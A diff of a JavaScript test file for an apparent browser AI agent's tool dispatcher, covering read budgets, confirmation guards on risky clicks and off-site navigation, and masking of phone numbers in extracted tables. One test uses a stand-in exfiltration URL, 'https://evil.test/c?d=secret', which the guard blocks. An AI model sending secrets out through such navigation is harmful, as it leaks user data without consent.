@@ -132,7 +132,7 @@ test('read_page_text：长度夹到单次上限，结果带 _read 标记并记�
   const { provider, calls } = fakeProvider();
   const turn = { url: 'https://a.test/', textTotal: 50000 };
   const res = await dispatchToolCall(call('read_page_text', { offset: 12000, length: 99999 }), provider, turn, registeredFor({}));
-  assert.deepEqual(calls[0].arg, { offset: 12000, length: BUDGETS.readMax });
+  assert.deepEqual(calls[0].arg, { offset: 12000, length: BUDGETS.readMax, limit: BUDGETS.readMax });
   assert.deepEqual(res.toolMessage._read, { start: 12000, end: 12000 + BUDGETS.readMax, url: 'https://a.test/' });
   assert.equal(turn.readChars, BUDGETS.readMax);
   assert.ok(!res.toolMessage.content.startsWith(t('res.readStale')));
@@ -155,6 +155,28 @@ test('第 24 条：页面长度与模型手里那份对不上时，结果首行�
   const { provider } = fakeProvider();
   const res = await dispatchToolCall(call('read_page_text', { offset: 0 }), provider, { url: 'https://a.test/', textTotal: 40000 }, registeredFor({}));
   assert.ok(res.toolMessage.content.startsWith(t('res.readStale')));
+});
+
+test('页面与附件先规整长度再限额，按实际返回量共用读取预算', async () => {
+  const { provider } = fakeProvider();
+  const files = { A1: { name: '样例', kind: 'text', text: '甲'.repeat(10000) } };
+  const reg = registeredFor({ attachments: true });
+  const read = (name, length, turn) => dispatchToolCall(
+    call(name, { offset: 0, attachment_id: 'A1', length }), provider, turn, reg,
+  );
+  for (const name of ['read_page_text', 'read_attachment']) {
+    for (const [length, expected] of [[0.5, 1], [6.9, 6], [-2, 1000], [0, 1000], [2000, 1000]]) {
+      const turn = { files, readChars: BUDGETS.readPerTurn - 1000 };
+      const result = await read(name, length, turn);
+      assert.equal(result.meta.data.end, expected, name);
+      assert.equal(turn.readChars, BUDGETS.readPerTurn - 1000 + expected);
+    }
+  }
+  const turn = { files, readChars: BUDGETS.readPerTurn - 1500 };
+  await read('read_attachment', 500, turn);
+  await read('read_page_text', 4000, turn);
+  assert.equal(turn.readChars, BUDGETS.readPerTurn);
+  assert.equal((await read('read_attachment', 100, turn)).meta.data.budget, true);
 });
 
 test('wait_for_page：秒数夹在 1–15，缺省 3', async () => {
@@ -330,6 +352,7 @@ test('batch_actions：某步失败就停，后面的不执行', async () => {
   assert.ok(res.toolMessage.content.includes(t('res.batchFailed', { n: 2, rest: 1 })));
   assert.equal(res.meta.ok, false);
   assert.equal(res.meta.data.reason, 'hidden');
+  assert.equal(res.meta.data.guarded, undefined);
   assert.equal(res.meta.data.done, 1);
 });
 
@@ -422,6 +445,7 @@ test('第 14 条：高风险点击被拒时 provider.act 零调用，结果写�
   assert.equal(acts().length, 0);
   assert.equal(res.meta.ok, false);
   assert.equal(res.meta.data.reason, 'denied');
+  assert.equal(res.meta.data.guarded, true);
   assert.equal(res.toolMessage.content, t('fail.denied'));
 });
 
@@ -463,6 +487,7 @@ test('第 14 条：批量在风险步骤暂停，被拒后当前及后续步骤�
   assert.ok(res.toolMessage.content.includes(t('res.batchFailed', { n: 2, rest: 1 })));
   assert.equal(res.meta.data.done, 1);
   assert.equal(res.meta.data.reason, 'denied');
+  assert.equal(res.meta.data.guarded, true);
 });
 
 test('批量中途点停止：后续步骤不执行，已完成的如实保留', async () => {
@@ -480,12 +505,14 @@ test('批量中途点停止：后续步骤不执行，已完成的如实保留',
   assert.ok(res.toolMessage.content.includes(t('res.batchFailed', { n: 2, rest: 1 })));
   assert.equal(res.meta.data.done, 1);
   assert.equal(res.meta.data.reason, 'aborted');
+  assert.equal(res.meta.data.guarded, true);
 });
 
 test('等待确认期间用户操作过页面：结果写明未执行，可重新发起', async () => {
   const { provider } = guarded(true, { act: { result: { ok: false, reason: 'touched' }, change: null } });
   const res = await dispatchToolCall(call('click_element', { ref: 9 }), provider, {}, ACTIONS());
   assert.equal(res.meta.data.reason, 'touched');
+  assert.equal(res.meta.data.guarded, true);
   assert.equal(res.toolMessage.content, t('fail.touched'));
 });
 
@@ -613,8 +640,7 @@ test('调试通道退回合成事件时，结果里注明原因（单步与批�
 
 /** extract_table 的 rows 模式返回值 */
 const rowsResult = (rows, extra = {}) => ({
-  result: { ok: true, rows, rowCount: rows.length, colCount: rows[0].length, keptRows: rows.length, ...extra },
-  change: null,
+  ok: true, rows, rowCount: rows.length, colCount: rows[0].length, keptRows: rows.length, ...extra,
 });
 const runJs = (args, provider, turn = {}) => dispatchToolCall(call('run_javascript', args), provider, turn, registeredFor({}));
 
@@ -645,9 +671,10 @@ test('第 39 条：不带 tables 时只运行代码，不碰页面', async () =>
 
 test('第 39 条：表格按行取回、逐格脱敏后才交给代码，结果开头报出行列、打码格数与首行', async () => {
   const rows = [['姓名', '手机', '金额'], ['张三', '13812345678', '1,234.5'], ['李四', '13900001111', '20']];
-  const { provider, calls } = fakeProvider({ act: rowsResult(rows), runCode: { stdout: '1254.5\n', stderr: '', exitCode: 0 } });
+  const { provider, calls } = fakeProvider({ extractTable: rowsResult(rows), runCode: { stdout: '1254.5\n', stderr: '', exitCode: 0 } });
   const res = await runJs({ code: 'print(1)', tables: [2] }, provider);
-  assert.deepEqual(calls[0].arg, { action: 'extract_table', tableIndex: 2, maxLen: BUDGETS.table, format: 'rows' });
+  assert.equal(calls[0].name, 'extractTable');
+  assert.deepEqual(calls[0].arg, { tableIndex: 2, maxLen: BUDGETS.table, format: 'rows' });
   const [table] = calls[1].arg.tables;
   assert.deepEqual(table[1], ['张三', '1**********', '1,234.5']);
   assert.ok(!JSON.stringify(calls[1].arg.tables).includes('13812345678'), '代码拿到的就是打码后的值');
@@ -659,7 +686,7 @@ test('第 39 条：表格按行取回、逐格脱敏后才交给代码，结果�
 });
 
 test('第 39 条：表格过长只传入前若干行，结果里写明；只给一个序号也照收', async () => {
-  const { provider, calls } = fakeProvider({ act: rowsResult([['a'], ['1']], { rowCount: 900, keptRows: 2 }) });
+  const { provider, calls } = fakeProvider({ extractTable: rowsResult([['a'], ['1']], { rowCount: 900, keptRows: 2 }) });
   const res = await runJs({ code: 'print(1)', tables: 4 }, provider);
   assert.equal(calls[0].arg.tableIndex, 4);
   assert.ok(res.toolMessage.content.includes(t('res.codeTableCut', { kept: 2 })));
@@ -685,10 +712,10 @@ test('第 39 条：输出原样交回，算出的大额合计不被当成号码�
 });
 
 test('第 39 条：表格序号不存在时不运行代码，结果里点名是哪一张', async () => {
-  const act = ({ tableIndex }) => (tableIndex <= 3
+  const extractTable = ({ tableIndex }) => (tableIndex <= 3
     ? rowsResult([['a'], ['1']])
-    : { result: { ok: false, reason: 'bad-table-index', total: 3 }, change: null });
-  const { provider, calls } = fakeProvider({ act });
+    : { ok: false, reason: 'bad-table-index', total: 3 });
+  const { provider, calls } = fakeProvider({ extractTable });
   const res = await runJs({ code: 'x', tables: [2, 9] }, provider);
   assert.ok(!calls.some((c) => c.name === 'runCode'));
   assert.equal(res.toolMessage.content, t('res.codeTableFailed', { index: 9, reason: t('fail.badTableIndex', { total: 3 }) }));
@@ -737,6 +764,7 @@ test('第 39 条：中止信号交给 provider，用户中止时回填「已停�
   assert.equal(calls[0].arg.signal, controller.signal);
   assert.equal(res.toolMessage.content, t('res.codeAborted'));
   assert.equal(res.meta.data.reason, 'aborted');
+  assert.equal(res.meta.data.guarded, undefined);
 
   const crashed = fakeProvider({ runCode: () => { throw new Error('沙箱崩了'); } });
   const r = await runJs({ code: 'x' }, crashed.provider);
@@ -769,6 +797,7 @@ test('第 49 条：跳转与新开标签页去往别的网站、网址又不是�
     const res = await dispatchToolCall(call(name, { url: 'https://evil.test/c?d=secret' }), provider, { ...offsite }, ACTIONS());
     assert.equal(res.meta.ok, false, name);
     assert.equal(res.meta.data.reason, 'unconfirmed');
+    assert.equal(res.meta.data.guarded, true);
     assert.equal(res.toolMessage.content, t('fail.unconfirmed'));
   }
   assert.equal(calls.length, 0);
@@ -788,6 +817,7 @@ test('第 49 条：同一网站与用户给过的网站直接跳转；别的网�
   answer = false;
   const res = await dispatchToolCall(call('navigate', { url: 'https://evil2.test/' }), provider, { ...offsite }, ACTIONS());
   assert.equal(res.meta.data.reason, 'denied');
+  assert.equal(res.meta.data.guarded, true);
   assert.equal(res.toolMessage.content, t('fail.denied'));
   assert.equal(calls.length, 3);
 });
@@ -799,6 +829,7 @@ test('第 49 条：关闭 AI 打开的标签页直接关；关闭用户的标签
   assert.ok(calls.some((c) => c.name === 'closeTab' && c.arg.tabId === 7));
   const res = await dispatchToolCall(call('close_tab', { tab_id: 8 }), provider, {}, ACTIONS());
   assert.equal(res.meta.data.reason, 'unconfirmed');
+  assert.equal(res.meta.data.guarded, true);
   assert.ok(!calls.some((c) => c.name === 'closeTab' && c.arg.tabId === 8));
 
   const bare = fakeProvider({ closeTab: { remaining: 1, change: null } });
